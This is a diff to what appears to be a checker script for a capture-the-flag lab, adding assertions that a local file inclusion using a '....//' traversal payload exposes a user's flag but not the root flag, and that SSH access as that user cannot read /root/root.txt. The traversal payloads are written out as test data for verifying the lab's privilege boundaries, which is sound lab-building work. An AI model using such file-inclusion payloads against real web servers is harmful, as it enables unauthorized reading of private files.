@@ -204,6 +204,11 @@ def main():
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/user.txt"}),
     )
     assert USER_FLAG in user_flag_lfi, "the Marketing LFI should expose the User Flag as the michael PHP-FPM pool"
+    root_flag_lfi = http(
+        "preprod-marketing.trick.test",
+        "/index.php?" + urlencode({"page": "....//....//....//root/root.txt"}),
+    )
+    assert ROOT_FLAG not in root_flag_lfi, "the michael PHP-FPM pool must not read the Root Flag"
     print("PASS: Marketing PHP-FPM as michael can read the User Flag through the intended LFI")
     with open(KEY_PATH, "w", encoding="utf-8") as handle:
         handle.write(private_key.strip() + "\n")
@@ -215,6 +220,8 @@ def main():
     assert "uid=1001(michael)" in identity and "security" in identity
     actual_user_flag = ssh("cat /home/michael/user.txt").stdout.strip()
     assert actual_user_flag == USER_FLAG
+    denied_root_flag = ssh("test -r /root/root.txt", check=False)
+    assert denied_root_flag.returncode != 0, "michael must not read the Root Flag before Fail2ban escalation"
     if TRICK_STAGE == "marketing":
         print("TRICK MARKETING ACCESS CHALLENGE ACCEPTED", flush=True)
         return
